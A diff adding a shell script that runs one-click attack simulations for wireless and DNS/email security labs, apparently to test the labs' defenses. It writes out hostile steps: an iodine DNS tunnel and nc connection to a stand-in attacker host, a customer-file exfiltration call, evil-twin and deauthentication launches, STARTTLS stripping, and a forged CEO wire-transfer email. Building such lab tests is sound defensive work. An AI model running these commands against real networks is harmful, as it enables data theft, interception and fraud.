@@ -1,0 +1,53 @@
+#!/bin/sh
+# defense-test NAME [ARGS]: the one-click defense tests of the cyber-wireless and cyber-dns-email labs.
+# Each one puts on the lab's own links what the lab's defense must see,
+# catch or refuse, and prints one line for the Tests panel. Lab links only; nothing leaves the lab.
+set -u
+name=${1:-}
+[ $# -gt 0 ] && shift
+
+case "$name" in
+  # wifi-rogue
+  rogue-twin)   exec sh /opt/run-twin.sh ;;      # a look-alike pyite-corp (open), channel 11
+  rogue-lan-ap) exec sh /opt/run-rogue.sh ;;     # an open free-wifi AP bridged onto the LAN
+  deauth-burst) exec sh /opt/run-deauth.sh ;;    # a burst of broadcast deauthentication frames
+
+  # wifi-enterprise-evil-twin
+  evil-twin)    exec sh /opt/twin/run.sh ;;      # a look-alike pyite-ent with its own EAP server
+
+  # dnsmail-tunnelling (on ws1)
+  dns-tunnel)
+    rm -f /tmp/tunnel-result
+    pkill -x iodine 2>/dev/null; ip link del dns0 2>/dev/null; sleep 1
+    timeout 25 iodine -f -r -P tunnelpass 192.168.50.2 t.attacker.example >/tmp/iodine.log 2>&1 &
+    for _ in $(seq 1 12); do ping -c1 -W1 172.16.0.1 >/dev/null 2>&1 && break; sleep 1; done
+    if ping -c2 -W2 172.16.0.1 >/dev/null 2>&1; then
+      b=$(timeout 5 nc -w 3 172.16.0.1 4444 2>/dev/null | head -1)
+      echo "tunnel up via the office resolver; reached the attacker: ${b:-<no banner>}" | tee /tmp/tunnel-result
+    else
+      echo "tunnel failed: iodine could not complete its handshake" | tee /tmp/tunnel-result
+      grep -m1 NXDOMAIN /tmp/iodine.log || tail -1 /tmp/iodine.log
+    fi
+    pkill -x iodine 2>/dev/null; ip link del dns0 2>/dev/null; true ;;
+  dns-exfil)
+    exec sh /root/exfil.sh /root/stolen/customers.csv ;;
+  dns-direct)
+    dig +tries=1 +time=2 @203.0.113.10 probe.x.attacker.example TXT >/dev/null 2>&1 || true
+    echo "ws1 tried to query 203.0.113.10 (the attacker's server) directly" ;;
+
+  # dnsmail-dnssec-bogus (on the router): forged answers for pyite.lab for N seconds
+  forged-dns)   exec dns-hijack "${1:-30}" ;;
+
+  # dnsmail-email-spf, -dkim, -dmarc (on attacker): a forged From: ceo@pyite.lab
+  forged-mail|lookalike-mail)
+    if [ "$name" = forged-mail ]; then env_from=ceo@pyite.lab; else env_from=ceo@pyite-lab.example; fi
+    printf 'From: Dana Boss <ceo@pyite.lab>\r\nTo: carol@partner.lab\r\nSubject: Urgent: wire transfer today\r\n\r\nPlease pay invoice 4471 before noon. Thanks.\r\n' |
+      curl -sv -m 10 smtp://mx2.partner.lab --mail-from "$env_from" --mail-rcpt carol@partner.lab -T - 2>&1 | grep -E '^< [245][0-9][0-9] ' | tail -1 ;;
+
+  # dnsmail-email-transport (on the router): STARTTLS removed on the path
+  starttls-removed) exec /root/attacks/strip-on "$@" ;;
+
+  *)
+    echo "usage: defense-test rogue-twin|rogue-lan-ap|deauth-burst|evil-twin|dns-tunnel|dns-exfil|dns-direct|forged-dns [secs]|forged-mail|lookalike-mail|starttls-removed ARGS" >&2
+    exit 2 ;;
+esac
